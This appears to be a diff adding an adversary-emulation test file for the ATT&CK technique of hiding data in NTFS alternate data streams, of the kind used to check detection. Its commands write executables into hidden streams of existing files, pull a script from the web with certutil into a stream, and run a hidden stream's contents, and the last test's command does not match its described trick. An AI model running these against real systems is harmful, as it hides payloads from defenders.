@@ -1,0 +1,37 @@
+{
+  "ID": "T1564.004",
+  "Title": "Hide Artifacts: NTFS File Attributes",
+  "Description": "Adversaries hide files and data from defenders by storing them in NTFS alternate data streams or other NTFS-specific structures so they are not visible through normal directory listings.",
+  "atomic_tests": [
+    {
+      "title": "Alternate Data Streams (ADS)",
+      "auto_generated_guid": "8822c3b0-d9f9-4daf-a043-49f4602364f4",
+      "description": "Uses a variety of native utilities (type, extrac32, findstr, certutil, makecab, print, reg, regedit, expand, esentutl) to write and hide payloads inside NTFS alternate data streams of existing files.",
+      "command": "type C:\\temp\\evil.exe > \"C:\\Program Files (x86)\\TeamViewer\\TeamViewer12_Logfile.log:evil.exe\"\nextrac32 #{path}\\procexp.cab #{path}\\file.txt:procexp.exe\nfindstr /V /L W3AllLov3DonaldTrump #{path}\\procexp.exe > #{path}\\file.txt:procexp.exe\ncertutil.exe -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1564.004/src/test.ps1 c:\\temp:ttt\nmakecab #{path}\\autoruns.exe #{path}\\cabtest.txt:autoruns.cab\nprint /D:#{path}\\file.txt:autoruns.exe #{path}\\Autoruns.exe\nreg export HKLM\\SOFTWARE\\Microsoft\\Evilreg #{path}\\file.txt:evilreg.reg\nregedit /E #{path}\\file.txt:regfile.reg HKEY_CURRENT_USER\\MyCustomRegKey\nexpand \\\\webdav\\folder\\file.bat #{path}\\file.txt:file.bat\nesentutl.exe /y #{path}\\autoruns.exe /d #{path}\\file.txt:autoruns.exe /o\n"
+    },
+    {
+      "title": "Store file in Alternate Data Stream (ADS)",
+      "auto_generated_guid": "2ab75061-f5d5-4c1a-b666-ba2a50df5b02",
+      "description": "Hides a copy of an executable inside an alternate data stream of a desktop.ini file, mimicking the technique used by Astaroth malware.",
+      "command": "if (!(Test-Path C:\\Users\\Public\\Libraries\\yanki -PathType Container)) {\n    New-Item -ItemType Directory -Force -Path C:\\Users\\Public\\Libraries\\yanki\n    }\nStart-Process -FilePath \"$env:comspec\" -ArgumentList \"/c,type,#{payload_path},>,`\"#{ads_file_path}:#{ads_name}`\"\"\n"
+    },
+    {
+      "title": "Create ADS command prompt",
+      "auto_generated_guid": "17e7637a-ddaf-4a82-8622-377e20de8fdb",
+      "description": "Creates an alternate data stream on a file using cmd.exe and executes the hidden stream's contents as shell code.",
+      "command": "echo cmd /c echo \"Shell code execution.\"> #{file_name}:#{ads_filename}\nfor /f \"usebackq delims=?\" %i in (#{file_name}:#{ads_filename}) do %i\n"
+    },
+    {
+      "title": "Create ADS PowerShell",
+      "auto_generated_guid": "0045ea16-ed3c-4d4c-a9ee-15e44d1560d1",
+      "description": "Uses PowerShell's Set-Content with the -stream parameter to write data into hidden alternate data streams on files.",
+      "command": "echo \"test\" > #{file_name} | set-content -path test.txt -stream #{ads_filename} -value \"test\"\nset-content -path #{file_name} -stream #{ads_filename} -value \"test2\"\nset-content -path . -stream #{ads_filename} -value \"test3\"\n"
+    },
+    {
+      "title": "Create Hidden Directory via $index_allocation",
+      "auto_generated_guid": "3e6791e7-232c-481c-a680-a52f86b83fdf",
+      "description": "Creates a directory using the NTFS $index_allocation stream naming trick to hide a folder and its file contents from normal directory listings.",
+      "command": "md #{folder_name}\necho too many secrets > #{folder_name}\\#{hidden_filename}\n"
+    }
+  ]
+}
